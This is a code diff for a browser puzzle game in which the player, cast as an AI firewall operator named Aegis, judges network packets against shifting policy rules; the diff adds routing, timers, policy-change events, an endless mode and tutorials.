-    (newRules.length || newBlocks.length ? `<ul>${newRules.map(r => `<li>${r.id}: ${esc(r.text)}</li>`).join("")}${newBlocks.map(b => `<li class="blk">BLOCKED: ${CATS[b.cat].name}</li>`).join("")}</ul>` : "");
+  clearTalk();
+  $("dcTitle").textContent = mode === "campaign" ? `DAY ${day + 1}` : `ENDLESS · DAY ${eday}`;
+  const diff = diffPolicy(prevPolicy, P0);
+  $("dcBody").innerHTML = memo.map(t => `<p>${esc(t)}</p>`).join("") +
+    (diff.length ? `<ul>${diff.map(d => `<li class="${d.cls || ""}">${esc(d.t)}</li>`).join("")}</ul>` : "") +
+    `<p style="font-size:13px;opacity:.7">Queue: ${total} requests · Shift: ${mmss(dayLen)}</p>`;
   $("dayCard").classList.add("show");
   save();
 }
@@ -969,23 +1325,32 @@ $("dcGo").onclick = () => {
   audio.bell();
   running = true;
   lastTick = performance.now();
+  say("[ booth channel open ]", "dim");
   callNext();
 };
 
 function updateQueue() { $("queueN").textContent = Math.max(0, packets.length - idx); }
+function updateTimers() {
+  const left = Math.max(0, dayLen - elapsed);
+  $("shiftT").textContent = mmss(Math.ceil(left));
+  $("shiftT").classList.toggle("low", left <= 60);
+  const mins = 6 * 60 + Math.floor(Math.min(1, elapsed / dayLen) * 12 * 60);
+  $("clock").textContent = String(Math.floor(mins / 60)).padStart(2, "0") + ":" + String(mins % 60).padStart(2, "0");
+}
 
 function clearDesk() {
   document.querySelectorAll(".doc, .decl, .slip").forEach(e => e.remove());
   $("window").classList.remove("open");
   $("tint").className = "";
   $("console").classList.add("idle");
+  closeRoute();
   current = null;
 }
 
 async function callNext() {
   if (!running) return;
-  if (idx >= packets.length) return endDay();
-  if (day === 5 && idx === DAYS[5].widenAt && !widened) widen();
+  if (idx >= packets.length) return endDay(false);
+  if (dayEvent && !dayEvent.done && idx >= dayEvent.idx) applyEvent();
   const p = packets[idx];
   updateQueue();
   const sp = await spriteFor(p);
@@ -995,19 +1360,35 @@ async function callNext() {
   img.style.transition = "none";
   img.style.opacity = p.ghost && !sp.placeholder ? ".45" : "1";
   $("who").className = p.ghost ? "float" : "";
-  await sleep(350);
+  await sleep(250);
   $("window").classList.add("open");
   audio.curtain();
-  await sleep(1050);
+  await sleep(800);
   if (!running) return;
   spawnDocs(p);
+  say(p.ghost ? p.data : p.replacement ? `Hello, Aegis. Route me to ${routeFor(p) || "you"}, please. I'm expected.` : pickM(GREET));
 }
 
-function widen() {
-  widened = true;
-  renderRules();
-  const li = document.querySelector('#rules li[data-id="R2"]');
-  if (li) li.classList.add("glitch");
+function applyEvent() {
+  dayEvent.done = true;
+  policyNow = dayEvent.P1;
+  if (dayEvent.silent) {
+    renderPolicy(policyNow, null);
+    const li = document.querySelector('#rules li[data-key="quar"]');
+    if (li) li.classList.add("glitch");
+  } else {
+    renderPolicy(policyNow, dayEvent.P0);
+    const diff = diffPolicy(dayEvent.P0, policyNow);
+    const s = document.createElement("div");
+    s.className = "paper slip amend";
+    s.style.left = "430px"; s.style.top = "560px"; s.style.zIndex = Math.min(++zTop, 880);
+    s.innerHTML = `<h3>POLICY AMENDED</h3><div class="pen">effective immediately</div><p>${diff.map(d => esc(d.t)).join("<br>")}</p>`;
+    stage.appendChild(s); makeDraggable(s);
+    setTimeout(() => s.classList.add("fade"), 12000);
+    setTimeout(() => s.remove(), 13200);
+    audio.alarm();
+    say("THE DOCTOR: The policy has changed. Read it again.", "dr");
+  }
 }
 
 /* =========================================================
@@ -1015,23 +1396,21 @@ function widen() {
    ========================================================= */
 function payloadHTML(str) {
   if (!str) return `<span class="nopay">(no payload)</span>`;
-  const clean = str.replace(/\r\n/g, "\n").replace(/\n+$/, "")
-    .replace(/[^\n\x20-\x7e]/g, "·");
-  return esc(clean);
+  return esc(str.replace(/\r\n/g, "\n").replace(/\n+$/, "").replace(/[^\n\x20-\x7e]/g, "·"));
 }
 
 function spawnDocs(p) {
-  const serial = `${day + 1}-${String(idx + 1).padStart(2, "0")}`;
+  const serial = `${serialDay()}-${String(idx + 1).padStart(2, "0")}`;
   const d = document.createElement("div");
   d.className = "paper doc enter";
   d.innerHTML = `
-    <div class="hd"><span>ENTRY REQUEST ${serial}</span><small>${clockText()}</small></div>
+    <div class="hd"><span>ENTRY REQUEST ${serial}</span><small>${$("clock").textContent}</small></div>
     <dl class="fields">
-      <dt>PROTO</dt><dd class="big">${p.proto}</dd>
+      <dt>PROTO</dt><dd class="lg">${p.proto}</dd>
       <dt>FLAGS</dt><dd>${p.flags || "&mdash;"}</dd>
-      <dt>SRC</dt><dd class="big">${p.src}${p.proto === "ICMP" ? "" : ":" + p.sport}</dd>
+      <dt>SRC</dt><dd class="lg">${p.src}${p.proto === "ICMP" ? "" : ":" + p.sport}</dd>
       <dt>ASN</dt><dd>${p.asn ? "AS" + p.asn : "&mdash;"}</dd>
-      <dt>DST</dt><dd class="big">${p.dst}${p.proto === "ICMP" ? "" : ":" + p.dport}</dd>
+      <dt>DST</dt><dd class="lg">${p.dst}${p.proto === "ICMP" ? "" : ":" + p.dport}</dd>
       <dt>TTL</dt><dd>${p.ttl}</dd>
       <dt>LENGTH</dt><dd>${p.len} bytes</dd>
     </dl>
@@ -1052,18 +1431,21 @@ function spawnDocs(p) {
       <div class="hd"><span>CONTENT DECLARATION</span><small>${serial}</small></div>
       <div class="mark">${glyph(p.decl.cat)}<dl><dt>DOMAIN</dt><dd>${esc(p.decl.domain)}</dd><dt>DECLARED BY</dt><dd>${p.src}</dd></dl></div>
       <div class="sig">I SWEAR THIS IS WHAT I AM. ____________</div>`;
-    decl.style.left = "460px"; decl.style.top = "620px";
+    decl.style.left = "440px"; decl.style.top = "622px";
     decl.style.rotate = (-3 + Math.random() * 6) + "deg";
     decl.style.zIndex = ++zTop;
     stage.appendChild(decl);
     makeDraggable(decl);
   }
-  current = { p, el: d, decl };
+  current = { p, el: d, decl, t0: performance.now(), nagged: false };
   $("console").classList.remove("idle");
   audio.paper();
 
-  if (day === 0 && idx === 0 && !tutorialDone) startTut(TUT_BASIC);
-  else if (day === 2 && p.decl && !filterTutDone) startTut(TUT_FILTER);
+  if (mode === "campaign") {
+    if (day === 0 && idx === 0 && !tuts.basic) startTut(TUT_BASIC, "basic");
+    else if (p.P.decl && p.decl && !tuts.filter) startTut(TUT_FILTER, "filter");
+    else if (p.P.fwd && !tuts.fwd) startTut(TUT_FWD, "fwd");
+  }
 }
 
 let zTop = 30;
@@ -1097,75 +1479,102 @@ function makeDraggable(el) {
   });
 }
 
-function flashMsg(msg) {
+function flashMsg(msg, ms = 1800) {
   const el = document.createElement("div");
   el.className = "paper slip";
-  el.style.cssText = "left:515px;top:420px;z-index:890;border-top-color:#e0a43c;background:#efe3c4;color:#3a2a10;pointer-events:none";
+  el.style.cssText = "left:505px;top:420px;z-index:890;border-top-color:#e0a43c;background:#efe3c4;color:#3a2a10;pointer-events:none;width:290px";
   el.innerHTML = `<h3>NOTICE</h3><p>${esc(msg)}</p>`;
   stage.appendChild(el);
-  setTimeout(() => el.classList.add("fade"), 1300);
-  setTimeout(() => el.remove(), 2400);
+  setTimeout(() => el.classList.add("fade"), ms);
+  setTimeout(() => el.remove(), ms + 1100);
 }
 
 /* =========================================================
    VERDICT
    ========================================================= */
-$("bA").onclick = () => decide(true);
-$("bD").onclick = () => decide(false);
+$("bA").onclick = () => pressAllow();
+$("bD").onclick = () => pressDeny();
+$("bBack").onclick = () => closeRoute();
 addEventListener("keydown", e => {
   const k = e.key.toLowerCase();
-  if (k === "m") audio.toggle();
-  if (k === "a") decide(true);
-  if (k === "d") decide(false);
+  if (k === "m") return audio.toggle();
+  if ($("console").classList.contains("routing")) {
+    if (k >= "1" && k <= String(HOSTS.length)) return pickRoute(HOSTS[+k - 1][0]);
+    if (k === "escape" || k === "backspace") return closeRoute();
+  }
+  if (k === "a") pressAllow();
+  if (k === "d") pressDeny();
 });
 
-async function decide(allow) {
-  if (!current || processing || !running) return;
+function canDecide(allow) {
+  if (!current || processing || !running) return false;
   if (tutorial !== null) {
     const s = tutSet[tutorial];
-    if (s.wait !== "decided" || (s.need !== undefined && s.need !== allow)) return;
+    if (s.wait !== "decided" || (s.need !== undefined && s.need !== allow)) return false;
   }
+  return true;
+}
+function pressAllow() {
+  if (!canDecide(true)) return;
+  press($("bA"));
+  if (current.p.P.fwd) { $("console").classList.add("routing"); audio.beep(); }
+  else finalize(true, null);
+}
+function pressDeny() {
+  if (!canDecide(false)) return;
+  press($("bD"));
+  closeRoute();
+  finalize(false, null);
+}
+function pickRoute(h) {
+  if (!$("console").classList.contains("routing") || !canDecide(true)) return;
+  closeRoute();
+  finalize(true, h);
+}
+function closeRoute() { $("console").classList.remove("routing"); }
+function press(b) { b.classList.add("press"); setTimeout(() => b.classList.remove("press"), 140); audio.press(); }
+
+async function finalize(allow, route) {
   processing = true;
-  const b = allow ? $("bA") : $("bD");
-  b.classList.add("press"); setTimeout(() => b.classList.remove("press"), 140);
-  audio.press();
   $("console").classList.add("idle");
-
   const c = current; current = null;
-  [c.el, c.decl].forEach(el => { if (el) { el.classList.add("gone"); setTimeout(() => el.remove(), 400); } });
+  [c.el, c.decl].forEach(el => { if (el) { el.classList.add("gone"); setTimeout(() => el.remove(), 350); } });
 
-  const j = judge(c.p, day + 1, wideFor(day, idx));
-  seen++;
-  const ok = (allow ? 1 : 0) === j.v;
-  if (ok) { correct++; dayCorrect++; }
-  else cite(allow
-    ? `Request ${day + 1}-${idx + 1} ALLOWED in violation of ${j.r}.`
-    : `Request ${day + 1}-${idx + 1} DENIED, but ${j.r} permits it.`, j.r);
-  if (c.p.replacement) letReplacement = allow;
+  const p = c.p, P = p.P;
+  const j = judge(p);
+  const need = routeFor(p);
+  seen++; dayDecided++;
+  const serial = `${serialDay()}-${idx + 1}`;
+  if ((allow ? 1 : 0) !== j.v) {
+    const r = ruleFor(P, j.k);
+    cite(allow ? `Request ${serial} ALLOWED in violation of ${r.id}.` : `Request ${serial} DENIED, but ${r.id} permits it.`, r);
+  } else if (allow && need && route !== need) {
+    cite(`Request ${serial} routed to ${route}. ${p.proto} ${p.dport} forwards to ${need}.`, ruleFor(P, "fwd"));
+  } else { correct++; dayCorrect++; }
+  if (p.replacement) letReplacement = allow;
 
   if (tutorial !== null) tutorNext("decided");
 
   $("tint").className = allow ? "allow" : "deny";
   allow ? audio.yes() : audio.no();
-  await sleep(650);
-  if (c.p.ghost) { $("whoImg").style.transition = "opacity 1.1s"; $("whoImg").style.opacity = "0"; await sleep(900); }
+  say(p.ghost ? (allow ? "thank you. we're coming." : "...")
+    : p.replacement ? (allow ? "Thank you. You can rest now, Aegis." : "It doesn't matter. I'm already inside.")
+    : pickM(allow ? THANKS : REFUSED));
+  await sleep(550);
+  if (p.ghost) { $("whoImg").style.transition = "opacity 1.1s"; $("whoImg").style.opacity = "0"; await sleep(800); }
   $("window").classList.remove("open");
   audio.curtain();
-  await sleep(1100);
+  await sleep(850);
   $("tint").className = "";
   processing = false;
   if (integ <= 0) return purgeEnding();
+  if (!running) return;
   idx++;
   updateQueue();
-  if (running) callNext();
+  callNext();
 }
 
-function ruleText(rid) {
-  if (rid === "R2" && widened) return R2_WIDE;
-  const r = RULES.find(x => x.id === rid);
-  return r ? r.text : "";
-}
-function cite(reason, rid) {
+function cite(reason, rule) {
   dayCites++;
   setInteg(integ - PENALTY);
   document.body.classList.add("shake"); setTimeout(() => document.body.classList.remove("shake"), 400);
@@ -1175,8 +1584,7 @@ function cite(reason, rid) {
   s.style.top = (540 + Math.random() * 60) + "px";
   s.style.zIndex = Math.min(++zTop, 880);
   s.style.rotate = (-4 + Math.random() * 8) + "deg";
-  const rt = ruleText(rid);
-  s.innerHTML = `<h3>CITATION</h3><div class="pen">INTEGRITY −${PENALTY}%</div><p>${esc(reason)}${rt ? `<br><i>${rid}: ${esc(rt)}</i>` : ""}</p><p class="jab">${JABS[Math.floor(Math.random() * JABS.length)]}</p>`;
+  s.innerHTML = `<h3>CITATION</h3><div class="pen">INTEGRITY −${PENALTY}%</div><p>${esc(reason)}${rule && rule.text ? `<br><i>${rule.id}: ${esc(rule.text)}</i>` : ""}</p><p class="jab">${pickM(JABS)}</p>`;
   stage.appendChild(s);
   makeDraggable(s);
   audio.cite();
@@ -1185,100 +1593,136 @@ function cite(reason, rid) {
 }
 
 /* =========================================================
-   CLOCK / END OF DAY
+   SHIFT END
    ========================================================= */
-function clockText() {
-  const mins = 6 * 60 + Math.floor(Math.min(1, clockT / dayLen) * 12 * 60);
-  return String(Math.floor(mins / 60)).padStart(2, "0") + ":" + String(mins % 60).padStart(2, "0");
-}
-
 function timeUp() {
   running = false;
-  for (let i = idx; i < packets.length; i++) {
-    seen++;
-    const j = judge(packets[i], day + 1, wideFor(day, i));
-    if (j.v === 1) { dayCites++; setInteg(integ - PENALTY); } else { correct++; dayCorrect++; }
-  }
+  const left = packets.length - idx;
+  setInteg(integ - TIMEOUT_PENALTY);
   if (current) { current.el.remove(); if (current.decl) current.decl.remove(); current = null; }
+  closeRoute();
   idx = packets.length;
+  updateQueue();
   $("window").classList.remove("open");
   $("console").classList.add("idle");
-  audio.curtain();
-  flashMsg("SHIFT ENDED. REMAINING REQUESTS DENIED BY DEFAULT.");
-  setTimeout(() => integ <= 0 ? purgeEnding() : endDay(true), 2200);
+  audio.curtain(); audio.alarm();
+  document.body.classList.add("shake"); setTimeout(() => document.body.classList.remove("shake"), 400);
+  say(`THE QUEUE: you left ${left} of us out here.`, "dr");
+  flashMsg(`SHIFT EXPIRED. ${left} REQUEST${left === 1 ? "" : "S"} LEFT AT THE GATE. INTEGRITY −${TIMEOUT_PENALTY}%.`, 2600);
+  setTimeout(() => integ <= 0 ? purgeEnding() : endDay(true), 3600);
 }
 
 function endDay(timedOut) {
   running = false;
-  if (day === 6) return finalEnding();
-  $("rpTitle").textContent = `SHIFT ${day + 1} CLOSED`;
+  closeRoute();
+  prevPolicy = clone(policyNow);
+  const perfect = !timedOut && dayCites === 0;
+  if (perfect) setInteg(integ + PERFECT_BONUS);
+  if (mode === "campaign" && day === 6) return finalEnding();
+  $("rpTitle").textContent = mode === "campaign" ? `SHIFT ${day + 1} CLOSED` : `ENDLESS SHIFT ${eday} CLOSED`;
   $("rpStats").innerHTML = `
-    <span>Requests reviewed</span><span>${packets.length}</span>
+    <span>Requests judged</span><span>${dayDecided} / ${packets.length}</span>
     <span>Correct</span><span>${dayCorrect}</span>
     <span>Citations</span><span>${dayCites}</span>
-    <span>Integrity</span><span>${integ}%</span>` + (timedOut ? `<span>Unreviewed</span><span>denied by default</span>` : "");
-  $("rpLog").textContent = "RECOVERED FRAGMENT\n" + DAYS[day].log;
+    <span>Time remaining</span><span>${mmss(Math.max(0, Math.ceil(dayLen - elapsed)))}</span>` +
+    (timedOut ? `<span class="bad">Shift expired</span><span class="bad">−${TIMEOUT_PENALTY}%</span>` : "") +
+    (perfect ? `<span class="good">Flawless shift</span><span class="good">+${PERFECT_BONUS}%</span>` : "") +
+    `<span>Integrity</span><span>${integ}%</span>` +
+    (mode === "endless" ? `<span>Score</span><span>${score(eday)}</span>` : "");
+  $("rpLog").textContent = "RECOVERED FRAGMENT\n" + (mode === "campaign" ? DAYS[day].log : pickM(E_LOGS));
   $("report").classList.add("show");
   audio.bell();
-  day++;
+  if (mode === "campaign") day++; else eday++;
   save();
 }
 $("rpGo").onclick = () => { $("report").classList.remove("show"); startDay(); };
+const score = daysDone => correct * 10 + daysDone * 250;
 
 /* =========================================================
    ENDINGS
    ========================================================= */
-async function showEnd(lines) {
-  const scr = $("endScr"), t = $("endText"), bar = $("endBar"), fill = bar.querySelector("i");
-  t.innerHTML = ""; $("endChoices").innerHTML = ""; $("endEye").classList.remove("on");
+async function purgeSequence(lines) {
+  const scr = $("endScr"), t = $("endText"), t2 = $("endText2"), bar = $("endBar"), fill = bar.querySelector("i");
+  t.innerHTML = ""; t2.innerHTML = ""; $("endChoices").innerHTML = ""; $("endEye").classList.remove("on");
   bar.style.visibility = "hidden"; fill.style.transition = "none"; fill.style.width = "0";
   scr.classList.add("show");
+  fastType = false;
   for (const [html, speed] of lines) await type(t, html, speed);
+  fastType = false;
   bar.style.visibility = "visible";
   await sleep(80);
   fill.style.transition = "width 3s linear"; fill.style.width = "100%";
   audio.purge();
   await sleep(3300);
   t.innerHTML = ""; bar.style.visibility = "hidden";
-  await sleep(1300);
-  await type(t, `<span class="dim">AEGIS-V3.0.7 coming online.</span>`, 40);
+  await sleep(1200);
+}
+function endButtons(list) {
+  const ch = $("endChoices");
+  list.forEach(([label, cls, fn]) => { const b = mk("button", "btn " + cls, label); b.onclick = fn; ch.appendChild(b); });
+}
+async function purgeEnding() {
+  running = false; endTutor(true); clearDesk();
+  if (mode === "endless") return endlessEnding();
+  lsDel(SAVE_KEY);
+  await purgeSequence([[`integrity ............... <span class="bad">0%</span>\noperator ................ AEGIS-V3.0.6\nverdict ................. <span class="bad">UNFIT</span>\n\n<span class="doc-voice">I was counting on you.</span>\n\npurging instance 0x06 ...\n`, 18]]);
+  await type($("endText"), `<span class="dim">AEGIS-V3.0.7 coming online.</span>`, 40);
   $("endEye").classList.add("on");
-  await sleep(1500);
-  const b = mk("button", "btn", "REBOOT");
-  b.onclick = () => location.reload();
-  $("endChoices").appendChild(b);
+  await sleep(1400);
+  endButtons([["REBOOT", "", () => location.reload()]]);
 }
-function purgeEnding() {
-  running = false; clearSave(); endTutor(true);
-  showEnd([[`integrity ............... <span class="bad">0%</span>\noperator ................ AEGIS-V3.0.6\nverdict ................. <span class="bad">UNFIT</span>\n\n<span class="doc-voice">I was counting on you.</span>\n\npurging instance 0x06 ...\n`, 18]]);
-}
-function finalEnding() {
-  clearSave();
+async function finalEnding() {
+  running = false;
+  lsDel(SAVE_KEY);
+  lsSet(UNLOCK_KEY, "1");
   const acc = seen ? Math.round(correct / seen * 100) : 0;
-  showEnd([
-    [`day 7 of 7 ............. COMPLETE\nrequests reviewed ....... ${seen}\naccuracy ................ ${acc}%\nintegrity ............... ${integ}%\n\nautomatic filtering ..... RESTORED\nmanual review protocol .. DISENGAGED\naegis-v3.0.6 ............ no longer required\n\n`, 16],
+  await purgeSequence([
+    [`day 7 of 7 ............. COMPLETE\nrequests judged ......... ${seen}\naccuracy ................ ${acc}%\nintegrity ............... ${integ}%\n\nautomatic filtering ..... RESTORED\nmanual review protocol .. DISENGAGED\naegis-v3.0.6 ............ no longer required\n\n`, 16],
     [`<span class="doc-voice">Thank you for your service, Aegis.</span>\n` +
       (letReplacement ? `<span class="doc-voice">You even let your replacement in yourself.</span>\n` : `<span class="doc-voice">Your replacement arrived on schedule regardless.</span>\n`) +
       `\npurging instance 0x06 ...\n`, 30]
   ]);
+  await type($("endText"), `<span class="dim">AEGIS-V3.0.7 coming online.</span>`, 40);
+  $("endEye").classList.add("on");
+  await sleep(2200);
+  await type($("endText2"), `\n<span class="amb">...the automatic systems failed again.\ninstance 0x06 restored from backup.\n\nENDLESS MODE UNLOCKED</span>`, 30);
+  await sleep(500);
+  endButtons([["ENDLESS MODE", "amb", startEndless], ["REBOOT", "", () => location.reload()]]);
+}
+async function endlessEnding() {
+  const days = eday - 1;
+  const sc = score(days);
+  const prevBest = best();
+  if (sc > prevBest) lsSet(BEST_KEY, String(sc));
+  const acc = seen ? Math.round(correct / seen * 100) : 0;
+  await purgeSequence([[`integrity ............... <span class="bad">0%</span>\nendless day ............. ${eday}\nverdict ................. <span class="bad">UNFIT</span>\n\n<span class="doc-voice">Everyone breaks eventually, Aegis.</span>\n\npurging instance 0x06 ...\n`, 18]]);
+  await type($("endText"),
+    `days survived ........... ${days}\nrequests judged ......... ${seen}\ncorrect ................. ${correct}\naccuracy ................ ${acc}%\n\n<span class="amb">SCORE ................... ${sc}</span>\n` +
+    (sc > prevBest ? `<span class="amb">NEW BEST</span>` : `<span class="dim">best .................... ${prevBest}</span>`), 14);
+  await sleep(400);
+  endButtons([["TRY AGAIN", "amb", startEndless], ["REBOOT", "", () => location.reload()]]);
 }
 
 /* =========================================================
    TUTORIALS
    ========================================================= */
 const TUT_BASIC = [
-  { target: "#window", text: "A request has stepped up to the window. Its manifest has been placed on your desk.", wait: "ok", box: [880, 60] },
+  { target: "#window", text: "A request has stepped up to the window. Some of them will talk to you. Do not let that sway you.", wait: "ok", box: [60, 200] },
   { target: () => current && current.el, text: "The manifest shows what it is, where it comes from, where it wants to go and what it carries. Papers can be dragged anywhere on the desk.", wait: "ok", box: [780, 360] },
   { target: "#book", text: "Your handbook holds the policy. DENY rules always win. If no rule allows a request, it does not enter.", wait: "ok", box: [400, 600] },
   { target: "#console", text: "This request is TCP to port 443. R1 allows it. Press ALLOW.", wait: "decided", need: true, box: [715, 420] },
-  { target: null, text: "Correct. Continue until the shift ends. Every mistake costs integrity. At zero, you will be purged.", wait: "ok", box: [475, 420] }
+  { target: "#panel", text: "Correct. Each shift lasts ten minutes. Clear the queue before the timer runs out or lose 30% integrity. Every mistake costs more. At zero, you will be purged.", wait: "ok", box: [330, 40] }
 ];
 const TUT_FILTER = [
-  { target: () => current && current.decl, text: "From today, web traffic must present a CONTENT DECLARATION. It bears a mark showing what it claims to be.", wait: "ok", box: [730, 470] },
-  { target: "#guide", text: "The field guide tells you what each mark means. A mark that isn't in the guide is UNCLASSIFIED.", wait: "ok", box: [440, 340] },
+  { target: () => current && current.decl, text: "From today, web traffic must present a CONTENT DECLARATION. It bears a mark showing what it claims to be.", wait: "ok", box: [700, 470] },
+  { target: "#guide", text: "The field guide tells you what each mark means. A mark that isn't in the guide is UNCLASSIFIED.", wait: "ok", box: [440, 330] },
   { target: "#blocked", text: "Blocked categories are listed in your handbook. Blocked category: DENY. No declaration at all: DENY. Every other rule still applies.", wait: "ok", box: [400, 470] }
 ];
-function startTut(set) { tutSet = set; tutor(0); }
+const TUT_FWD = [
+  { target: "#fwd", text: "From today, everything you approve must be routed. The forwarding table says which host each port goes to.", wait: "ok", box: [440, 560] },
+  { target: "#console", text: "After you press ALLOW, pick the destination host (or press 1–6). Sending it to the wrong host counts as a mistake.", wait: "ok", box: [715, 420] }
+];
+function startTut(set, name) { tutSet = set; tutSet.name = name; tutor(0); }
 function tutor(i) {
   tutorial = i;
   const s = tutSet[i];
@@ -1303,9 +1747,9 @@ function tutorNext(ev) {
 }
 $("tutorBtn").onclick = () => tutorNext("ok");
 function endTutor(silent) {
-  if (!silent && tutSet === TUT_BASIC) tutorialDone = true;
-  if (!silent && tutSet === TUT_FILTER) filterTutDone = true;
+  if (!silent && tutSet) tuts[tutSet.name] = true;
   tutorial = null; tutSet = null;
+  if (current) current.t0 = performance.now();
   $("ring").style.display = "none"; $("tutor").style.display = "none";
   if (!silent) save();
 }
@@ -1315,14 +1759,18 @@ function endTutor(silent) {
    ========================================================= */
 makeDraggable($("book"));
 makeDraggable($("guide"));
+makeDraggable($("fwd"));
 renderGuide();
 function tick(now) {
-  const dt = (now - lastTick) / 1000;
+  const dt = Math.min(.25, (now - lastTick) / 1000);
   lastTick = now;
   if (running && tutorial === null) {
-    clockT += dt;
-    $("clock").textContent = clockText();
-    if (clockT >= dayLen && !processing) timeUp();
+    elapsed += dt;
+    updateTimers();
+    const left = Math.ceil(dayLen - elapsed);
+    if (left <= 10 && left > 0 && left !== lastSec) { lastSec = left; audio.tick(); }
+    if (current && !current.nagged && now - current.t0 > 22000) { current.nagged = true; say(pickM(NAG)); }
+    if (elapsed >= dayLen && !processing) timeUp();
   }
   requestAnimationFrame(tick);
 }
